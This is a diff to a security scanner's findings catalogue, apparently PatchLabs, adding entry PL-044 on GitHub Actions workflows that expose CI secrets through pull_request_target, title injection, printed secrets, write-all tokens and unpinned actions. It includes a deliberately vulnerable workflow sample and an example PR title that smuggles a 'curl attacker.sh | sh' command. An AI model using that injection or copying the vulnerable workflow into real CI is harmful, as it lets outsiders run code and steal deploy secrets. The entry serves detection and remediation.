@@ -1841,6 +1841,71 @@ where schemaname = 'public'
     related=["PL-002", "PL-004", "PL-019"],
 ))
 
+# ------------------------------------------------------------------ PL-044
+F.append(dict(
+    id="PL-044", slug="pl-044", group="code", line="code", status="live",
+    title="GitHub Actions workflow can hand your secrets to a stranger",
+    short="A pull request title, a branch name or a fork's code runs inside your CI with your deploy keys and a write token.",
+    desc="PL-044: a GitHub Actions workflow runs a stranger's pull request code with your secrets (pull_request_target), pastes an issue or PR title into a shell step, or prints secrets in a form log masking misses. How to check, and the fix.",
+    sev="critical", sevlabel="critical (pwn request) · high · medium · low", who="Anyone who can open an issue, comment or pull request on the repository",
+    found="PatchLabs Code and patchlabs-cli 0.11.0 (static, from 9 Dec 2026), reading .github/workflows/*.yml",
+    proof="Not lab-proven: file and line in the report, read from the workflow file",
+    what="""<p>Your CI usually holds the most valuable secrets you have: the npm or PyPI token, the cloud deploy key, the Supabase service key, a token that can push to <code>main</code>. PL-044 means one of your workflow files lets someone outside the team reach them. PatchLabs reads every file in <code>.github/workflows/</code> and reports five patterns:</p>
+<ul>
+<li><strong>Critical: pull request code runs with your secrets.</strong> The workflow is triggered by <code>pull_request_target</code> or <code>workflow_run</code> (which run with secrets and a write token, even for forks) and checks out the pull request's own code (<code>ref: ${{ github.event.pull_request.head.sha }}</code>, <code>git fetch … refs/pull/…/head</code>). Anyone can open a pull request whose <code>npm install</code> or test script sends your secrets to them. GitHub calls this a "pwn request".</li>
+<li><strong>High: untrusted text pasted into a script.</strong> <code>${{ github.event.issue.title }}</code>, a PR body, a comment, a commit message or <code>github.head_ref</code> written straight into a <code>run:</code> or <code>github-script</code> step. <code>${{ }}</code> is pasted into the script before it runs, so a title such as <code>"; curl attacker.sh | sh #</code> becomes a command.</li>
+<li><strong>High: a secret printed in a form masking misses.</strong> <code>toJSON(secrets)</code>, or a secret piped through <code>base64</code>, <code>rev</code> or <code>sed</code>. GitHub hides only the exact value in logs, and logs of a public repo are public.</li>
+<li><strong>Medium:</strong> <code>permissions: write-all</code>, so any step that is tricked can push code and publish releases.</li>
+<li><strong>Low:</strong> a third-party action used at <code>@main</code> or <code>@master</code>, so whoever controls that branch controls a step that sees your secrets.</li>
+</ul>""",
+    why="""<p>Workflows are copied from examples and AI assistants, and the risky versions work fine: <code>pull_request_target</code> is the trigger that "makes secrets work for forks", and echoing the issue title is the shortest way to use it. The risk is real and recent: in March 2025 the widely used <code>tj-actions/changed-files</code> action was changed to print CI secrets into build logs, and attacks on CI tokens through workflow injection and pwn requests have been reported on popular open-source projects since. Nothing in the app itself looks wrong, so app scanners never look here.</p>""",
+    vuln=sql("""on:
+  pull_request_target:            # runs with secrets, even for forks
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}   # the stranger's code
+      - run: npm ci && npm test   # their package.json scripts run here
+        env:
+          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}
+      - run: echo "Testing ${{ github.event.pull_request.title }}"   # title runs as shell""", ".github/workflows/test.yml (vulnerable)"),
+    check=sql("""# the free, open-source scanner (reads your files as text, sends nothing)
+uvx --from git+https://github.com/manra399/patchlabs-cli patchlabs scan .
+
+# or by hand
+grep -rn "pull_request_target\\|workflow_run" .github/workflows/
+grep -rn "github.event.*\\(title\\|body\\|head_ref\\|message\\)\\|github.head_ref" .github/workflows/
+grep -rn "toJSON(secrets)\\|write-all\\|@main\\|@master" .github/workflows/""", "check-pl-044"),
+    fix="""<p>Build and test pull requests with the plain <code>pull_request</code> trigger (no secrets, read-only token on forks). Keep <code>pull_request_target</code> only for jobs that label or comment and never check out the pull request's code. Pass event text through <code>env:</code> and quote it. Set the token to read-only at the top.</p>""" +
+    sql("""- on: pull_request_target
++ on: pull_request
++ permissions:
++   contents: read
+  jobs:
+    test:
+      steps:
+-       - uses: actions/checkout@v4
+-         with:
+-           ref: ${{ github.event.pull_request.head.sha }}
++       - uses: actions/checkout@v4
+        - run: npm ci && npm test
+-       - run: echo "Testing ${{ github.event.pull_request.title }}"
++       - run: echo "Testing $TITLE"
++         env:
++           TITLE: ${{ github.event.pull_request.title }}
+-       - uses: someone/deploy-action@main
++       - uses: someone/deploy-action@3f1e2d4c5b6a79881726354433221100aabbccdd  # v2.1.0""", ".github/workflows/test.yml (fixed)") +
+    """<p>If a secret was ever printed in a public log or reachable from a pull request workflow, rotate it: changing the workflow does not take back a copied token. If you need secrets to test forked pull requests, use a separate workflow that a maintainer starts by hand after reading the change.</p>""",
+    proof_tr=None, proof_note="""<p>This is a static read of your workflow files, not a test against GitHub, so it does not know whether your repository allows forks or which secrets a job really has. It errs on the side of silence: <code>head.sha</code> used only in a label or a status message is not flagged, actions from <code>actions/</code> and <code>github/</code> and reusable workflows at a branch are not flagged, and comment lines are ignored. On 9 Dec 2026 we ran it over the workflows of eight large public repositories: one finding, a branch name pasted into a shell step, which matches GitHub's own guidance.</p>""",
+    intended="""<p>A private repository that accepts no outside pull requests or issues lowers the risk of the first two patterns to your own team. Say so and the finding is closed, but keep the permissions and pinning fixes: they also protect you from a compromised action.</p>""",
+    sevwhy="""<p>Critical for a pwn request: one pull request from anyone runs code with your secrets and a write token, which can lead to a poisoned release. High for script injection and printed secrets, which need a crafted title or a public log. Medium and low for settings that make any other mistake worse.</p>""",
+    study=None, lint=None,
+    related=["PL-010", "PL-023", "PL-009"],
+))
+
 # ------------------------------------------------------------------ PL-043
 F.append(dict(
     id="PL-043", slug="pl-043", group="code", line="code", status="live",
@@ -2841,7 +2906,7 @@ FOUND_SHORT = {"PL-001": "RLS check · lab", "PL-002": "RLS check · lab", "PL-0
                "PL-016": "Lab · coming", "PL-019": "Code · SQL + app code", "PL-009": "Key scan · code",
                "PL-017": "Code · functions", "PL-018": "Code · config", "PL-020": "Code · frontend", "PL-021": "Code · webhooks",
                "PL-022": "Code · functions", "PL-023": "Code · lockfile + OSV", "PL-024": "Code · frontend",
-               "PL-025": "Code · Firebase rules", "PL-026": "Code · CORS headers", "PL-037": "Code · headers and AI prompts", "PL-038": "Code · SQL policies", "PL-039": "Code · login and SQL", "PL-041": "RLS check · lab", "PL-042": "Lab · Firebase emulator", "PL-043": "Code · API routes",
+               "PL-025": "Code · Firebase rules", "PL-026": "Code · CORS headers", "PL-037": "Code · headers and AI prompts", "PL-038": "Code · SQL policies", "PL-039": "Code · login and SQL", "PL-041": "RLS check · lab", "PL-042": "Lab · Firebase emulator", "PL-043": "Code · API routes", "PL-044": "Code · CI workflows",
                "PL-027": "Live · HTTPS redirect", "PL-028": "Live · certificate", "PL-029": "Live · headers", "PL-030": "Live · headers",
                "PL-031": "Live · headers", "PL-032": "Live · headers", "PL-033": "Live · cookies", "PL-034": "Live · page HTML",
                "PL-035": "Live · headers", "PL-036": "Live · headers", "PL-040": "Live · scripts and CSP"}
